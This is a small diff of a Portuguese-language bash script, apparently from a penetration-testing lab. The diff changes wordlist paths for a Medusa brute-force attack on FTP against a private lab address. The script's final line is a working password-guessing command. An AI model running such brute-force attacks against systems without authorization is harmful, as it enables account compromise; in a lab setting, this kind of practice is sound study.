@@ -5,8 +5,8 @@
 
 set -euo pipefail
 TARGET="${1:-192.168.56.101}"
-USERS="$(dirname "$0")/../wordlists/usuarios.txt"
-PASS="$(dirname "$0")/../wordlists/senhas.txt"
+USERS="$(dirname "$0")/usuarios.txt"
+PASS="$(dirname "$0")/senhas.txt"
 
 echo "[*] Medusa -> FTP em $TARGET"
 medusa -h "$TARGET" -U "$USERS" -P "$PASS" -M ftp -t 6
